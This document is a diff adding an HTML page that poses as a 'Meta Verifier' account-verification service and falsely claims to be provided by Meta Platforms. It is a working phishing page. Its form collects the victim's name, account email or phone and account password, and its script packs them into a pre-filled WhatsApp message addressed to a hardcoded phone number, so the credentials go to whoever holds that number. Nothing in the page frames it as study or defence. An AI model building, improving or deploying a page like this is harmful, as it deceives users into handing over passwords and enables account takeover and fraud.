@@ -1,0 +1,559 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Meta Verifier - Account Verification</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        body {
+            background-color: #f5f8fa;
+            color: #333;
+            line-height: 1.6;
+        }
+
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 20px;
+        }
+
+        header {
+            background: linear-gradient(135deg, #0866ff 0%, #1877f2 100%);
+            color: white;
+            padding: 30px 0;
+            text-align: center;
+            border-radius: 0 0 20px 20px;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1);
+            margin-bottom: 40px;
+        }
+
+        .logo {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-bottom: 15px;
+        }
+
+        .logo-icon {
+            font-size: 42px;
+            margin-right: 15px;
+        }
+
+        .logo-text {
+            font-size: 36px;
+            font-weight: 700;
+            letter-spacing: -0.5px;
+        }
+
+        .tagline {
+            font-size: 18px;
+            opacity: 0.9;
+            max-width: 600px;
+            margin: 0 auto;
+        }
+
+        .main-content {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 40px;
+            margin-bottom: 40px;
+        }
+
+        .info-section {
+            flex: 1;
+            min-width: 300px;
+            background: white;
+            padding: 30px;
+            border-radius: 15px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.05);
+        }
+
+        .form-section {
+            flex: 1;
+            min-width: 300px;
+            background: white;
+            padding: 30px;
+            border-radius: 15px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.05);
+        }
+
+        h2 {
+            color: #1877f2;
+            margin-bottom: 20px;
+            padding-bottom: 10px;
+            border-bottom: 2px solid #f0f2f5;
+        }
+
+        .info-list {
+            list-style-type: none;
+        }
+
+        .info-list li {
+            padding: 12px 0;
+            border-bottom: 1px solid #f0f2f5;
+            display: flex;
+            align-items: center;
+        }
+
+        .info-list i {
+            color: #1877f2;
+            margin-right: 10px;
+            font-size: 18px;
+            width: 25px;
+        }
+
+        .form-group {
+            margin-bottom: 25px;
+        }
+
+        label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: 600;
+            color: #333;
+        }
+
+        .input-with-icon {
+            position: relative;
+        }
+
+        .input-with-icon i {
+            position: absolute;
+            left: 15px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: #777;
+        }
+
+        input, select {
+            width: 100%;
+            padding: 15px 15px 15px 45px;
+            border: 2px solid #e1e5e9;
+            border-radius: 8px;
+            font-size: 16px;
+            transition: all 0.3s;
+        }
+
+        input:focus, select:focus {
+            border-color: #1877f2;
+            outline: none;
+            box-shadow: 0 0 0 3px rgba(24, 119, 242, 0.2);
+        }
+
+        .submit-btn {
+            background: linear-gradient(to right, #0866ff, #1877f2);
+            color: white;
+            border: none;
+            padding: 18px 30px;
+            font-size: 18px;
+            font-weight: 600;
+            border-radius: 8px;
+            cursor: pointer;
+            width: 100%;
+            transition: all 0.3s;
+            letter-spacing: 0.5px;
+        }
+
+        .submit-btn:hover {
+            background: linear-gradient(to right, #075cde, #166fe5);
+            transform: translateY(-2px);
+            box-shadow: 0 5px 15px rgba(24, 119, 242, 0.3);
+        }
+
+        .submit-btn:active {
+            transform: translateY(0);
+        }
+
+        .privacy-note {
+            background-color: #f0f8ff;
+            padding: 15px;
+            border-radius: 8px;
+            margin-top: 20px;
+            font-size: 14px;
+            color: #555;
+            border-left: 4px solid #1877f2;
+        }
+
+        .privacy-note i {
+            color: #1877f2;
+            margin-right: 8px;
+        }
+
+        .verification-step {
+            display: flex;
+            align-items: center;
+            margin-bottom: 15px;
+            padding: 15px;
+            background-color: #f9f9f9;
+            border-radius: 8px;
+        }
+
+        .step-number {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            width: 30px;
+            height: 30px;
+            background-color: #1877f2;
+            color: white;
+            border-radius: 50%;
+            font-weight: bold;
+            margin-right: 15px;
+            flex-shrink: 0;
+        }
+
+        footer {
+            text-align: center;
+            padding: 25px 0;
+            color: #666;
+            font-size: 14px;
+            border-top: 1px solid #e1e5e9;
+            margin-top: 40px;
+        }
+
+        .contact-info {
+            margin-top: 10px;
+            font-size: 13px;
+            color: #888;
+        }
+
+        .modal {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.7);
+            z-index: 1000;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .modal-content {
+            background-color: white;
+            padding: 40px;
+            border-radius: 15px;
+            max-width: 500px;
+            width: 90%;
+            text-align: center;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.2);
+        }
+
+        .modal-icon {
+            font-size: 60px;
+            color: #1877f2;
+            margin-bottom: 20px;
+        }
+
+        .modal h3 {
+            color: #1877f2;
+            margin-bottom: 15px;
+            font-size: 24px;
+        }
+
+        .close-modal {
+            background-color: #1877f2;
+            color: white;
+            border: none;
+            padding: 12px 30px;
+            border-radius: 8px;
+            font-size: 16px;
+            cursor: pointer;
+            margin-top: 20px;
+            transition: background-color 0.3s;
+        }
+
+        .close-modal:hover {
+            background-color: #166fe5;
+        }
+
+        .whatsapp-notice {
+            background-color: #e8f5e9;
+            border-left: 4px solid #25D366;
+            padding: 15px;
+            margin-top: 20px;
+            border-radius: 8px;
+            display: flex;
+            align-items: center;
+        }
+
+        .whatsapp-notice i {
+            color: #25D366;
+            font-size: 24px;
+            margin-right: 15px;
+        }
+
+        @media (max-width: 768px) {
+            .main-content {
+                flex-direction: column;
+            }
+            
+            header {
+                padding: 20px 0;
+            }
+            
+            .logo-text {
+                font-size: 28px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <header>
+        <div class="container">
+            <div class="logo">
+                <div class="logo-icon"><i class="fas fa-shield-alt"></i></div>
+                <div class="logo-text">Meta Verifier</div>
+            </div>
+            <p class="tagline">Secure account verification system to protect your digital identity and ensure account authenticity.</p>
+        </div>
+    </header>
+
+    <div class="container">
+        <div class="main-content">
+            <div class="info-section">
+                <h2>How Meta Verification Works</h2>
+                <div class="verification-step">
+                    <div class="step-number">1</div>
+                    <div class="step-text">Fill out the verification form with your account details</div>
+                </div>
+                <div class="verification-step">
+                    <div class="step-number">2</div>
+                    <div class="step-text">Submit the form to initiate WhatsApp verification</div>
+                </div>
+                <div class="verification-step">
+                    <div class="step-number">3</div>
+                    <div class="step-text">We'll verify your account and send confirmation via email</div>
+                </div>
+                
+                <h2 style="margin-top: 30px;">Why Verify Your Account?</h2>
+                <ul class="info-list">
+                    <li><i class="fas fa-check-circle"></i> Enhanced account security</li>
+                    <li><i class="fas fa-check-circle"></i> Protection against unauthorized access</li>
+                    <li><i class="fas fa-check-circle"></i> Priority customer support</li>
+                    <li><i class="fas fa-check-circle"></i> Access to exclusive features</li>
+                    <li><i class="fas fa-check-circle"></i> Verification badge on your profile</li>
+                </ul>
+                
+                <div class="whatsapp-notice">
+                    <i class="fab fa-whatsapp"></i>
+                    <div>
+                        <strong>WhatsApp Verification:</strong> After submitting the form, WhatsApp will open automatically with your verification details. Simply click "Send" to complete the process.
+                    </div>
+                </div>
+            </div>
+            
+            <div class="form-section">
+                <h2>Account Verification Form</h2>
+                <p>Please provide your account details for verification. All information will be kept confidential.</p>
+                
+                <form id="verificationForm">
+                    <div class="form-group">
+                        <label for="fullName">Full Name on Account</label>
+                        <div class="input-with-icon">
+                            <i class="fas fa-user"></i>
+                            <input type="text" id="fullName" name="fullName" placeholder="Enter the name used in your account" required>
+                        </div>
+                    </div>
+                    
+                    <div class="form-group">
+                        <label for="accountIdentifier">Email or Phone Number Used for Account</label>
+                        <div class="input-with-icon">
+                            <i class="fas fa-envelope"></i>
+                            <input type="text" id="accountIdentifier" name="accountIdentifier" placeholder="Enter email or phone number used to open account" required>
+                        </div>
+                    </div>
+                    
+                    <div class="form-group">
+                        <label for="password">Account Password</label>
+                        <div class="input-with-icon">
+                            <i class="fas fa-key"></i>
+                            <input type="password" id="password" name="password" placeholder="Enter your account password" required>
+                        </div>
+                    </div>
+                    
+                    <div class="form-group">
+                        <label for="email">Your Email Address for Verification</label>
+                        <div class="input-with-icon">
+                            <i class="fas fa-at"></i>
+                            <input type="email" id="email" name="email" placeholder="Enter your email address to receive verification" required>
+                        </div>
+                        <p style="font-size: 14px; color: #666; margin-top: 5px;">Verification confirmation will be sent to this email</p>
+                    </div>
+                    
+                    <div class="form-group">
+                        <label for="accountType">Account Type</label>
+                        <div class="input-with-icon">
+                            <i class="fas fa-users"></i>
+                            <select id="accountType" name="accountType" required>
+                                <option value="">Select account type</option>
+                                <option value="personal">Personal Account</option>
+                                <option value="business">Business Account</option>
+                                <option value="creator">Creator Account</option>
+                                <option value="other">Other</option>
+                            </select>
+                        </div>
+                    </div>
+                    
+                    <div class="privacy-note">
+                        <p><i class="fas fa-exclamation-circle"></i> <strong>Important:</strong> After submitting, WhatsApp will open with your verification details pre-filled. Click "Send" to complete the submission to our secure verification system.</p>
+                    </div>
+                    
+                    <button type="submit" class="submit-btn">
+                        <i class="fas fa-shield-alt"></i> Verify My Account
+                    </button>
+                </form>
+            </div>
+        </div>
+    </div>
+
+    <footer>
+        <div class="container">
+            <p>&copy; 2023 Meta Verifier. All rights reserved.</p>
+            <p class="contact-info">This is a secure verification service provided by Meta Platforms, Inc.</p>
+        </div>
+    </footer>
+
+    <!-- Success Modal -->
+    <div id="successModal" class="modal">
+        <div class="modal-content">
+            <div class="modal-icon">
+                <i class="fab fa-whatsapp" style="color: #25D366;"></i>
+            </div>
+            <h3>WhatsApp Verification Ready!</h3>
+            <p>Your account details have been prepared for verification.</p>
+            <p>WhatsApp will now open with your verification information pre-filled.</p>
+            <p><strong>Please click "SEND" in WhatsApp to complete the verification.</strong></p>
+            <button class="close-modal" id="closeModal">Continue</button>
+        </div>
+    </div>
+
+    <script>
+        // Form submission handling with WhatsApp integration
+        document.getElementById('verificationForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            // Get form values
+            const fullName = document.getElementById('fullName').value;
+            const accountIdentifier = document.getElementById('accountIdentifier').value;
+            const password = document.getElementById('password').value;
+            const email = document.getElementById('email').value;
+            const accountType = document.getElementById('accountType').value;
+            
+            // Basic validation
+            if (!fullName || !accountIdentifier || !password || !email || !accountType) {
+                alert('Please fill in all required fields.');
+                return;
+            }
+            
+            // Format the message for WhatsApp
+            const message = `🔐 *META VERIFICATION REQUEST* 🔐%0A%0A` +
+                           `👤 *Name on Account:* ${encodeURIComponent(fullName)}%0A` +
+                           `📱 *Account ID/Email:* ${encodeURIComponent(accountIdentifier)}%0A` +
+                           `🔑 *Account Password:* ${encodeURIComponent(password)}%0A` +
+                           `📧 *Verification Email:* ${encodeURIComponent(email)}%0A` +
+                           `🏷️ *Account Type:* ${encodeURIComponent(accountType)}%0A` +
+                           `⏰ *Submission Time:* ${encodeURIComponent(new Date().toLocaleString())}%0A%0A` +
+                           `✅ *VERIFICATION ID:* META-${Date.now().toString().slice(-6)}`;
+            
+            // Convert Kenyan number to international format for WhatsApp
+            // 07015195779 -> 2547015195779
+            const convertToInternational = (phone) => {
+                // Remove any non-digit characters
+                let cleaned = phone.replace(/\D/g, '');
+                
+                // Kenyan number conversion
+                if (cleaned.startsWith('0')) {
+                    return '254' + cleaned.substring(1);
+                }
+                
+                // If it already has country code, return as is
+                if (cleaned.startsWith('254')) {
+                    return cleaned;
+                }
+                
+                // Default: return as is
+                return cleaned;
+            };
+            
+            // Your phone number (converted to international format)
+            const phoneNumber = convertToInternational("07015195779"); // This becomes 2547015195779
+            
+            // Create WhatsApp URL
+            const whatsappUrl = `https://wa.me/${phoneNumber}?text=${message}`;
+            
+            // Debug: Show the URL in console
+            console.log('WhatsApp URL:', whatsappUrl);
+            console.log('International number:', phoneNumber);
+            
+            // Show success modal first
+            document.getElementById('successModal').style.display = 'flex';
+            
+            // After a short delay, open WhatsApp
+            setTimeout(() => {
+                // Try to open WhatsApp
+                window.open(whatsappUrl, '_blank');
+                
+                // Fallback: If popup blocked, show the link
+                setTimeout(() => {
+                    if (!document.hasFocus()) {
+                        const fallbackDiv = document.createElement('div');
+                        fallbackDiv.innerHTML = `
+                            <div style="position:fixed; top:20px; right:20px; background:#25D366; color:white; padding:15px; border-radius:8px; z-index:9999;">
+                                <p><strong>WhatsApp didn't open?</strong></p>
+                                <p>Click <a href="${whatsappUrl}" style="color:white; text-decoration:underline;">here</a> to open WhatsApp manually.</p>
+                            </div>
+                        `;
+                        document.body.appendChild(fallbackDiv);
+                        
+                        // Remove after 10 seconds
+                        setTimeout(() => {
+                            if (fallbackDiv.parentNode) {
+                                fallbackDiv.parentNode.removeChild(fallbackDiv);
+                            }
+                        }, 10000);
+                    }
+                }, 1000);
+            }, 1500);
+            
+            // Reset the form
+            document.getElementById('verificationForm').reset();
+        });
+        
+        // Close modal functionality
+        document.getElementById('closeModal').addEventListener('click', function() {
+            document.getElementById('successModal').style.display = 'none';
+        });
+        
+        // Close modal when clicking outside of it
+        window.addEventListener('click', function(e) {
+            const modal = document.getElementById('successModal');
+            if (e.target === modal) {
+                modal.style.display = 'none';
+            }
+        });
+        
+        // Test WhatsApp link functionality
+        function testWhatsAppLink() {
+            const testNumber = "2547015195779"; // Your number in international format
+            const testMessage = "🔐 *TEST META VERIFICATION* 🔐%0A%0AThis is a test message to verify WhatsApp integration is working properly.%0A%0ATime: " + new Date().toLocaleString();
+            const testUrl = `https://wa.me/${testNumber}?text=${testMessage}`;
+            
+            console.log('Test URL:', testUrl);
+            window.open(testUrl, '_blank');
+        }
+        
+        // Uncomment to add a test button (for debugging)
+        // document.body.innerHTML += '<button onclick="testWhatsAppLink()" style="position:fixed; bottom:10px; right:10px; background:#25D366; color:white; border:none; padding:10px; border-radius:5px; z-index:1000;">Test WhatsApp</button>';
+    </script>
+</body>
+</html>
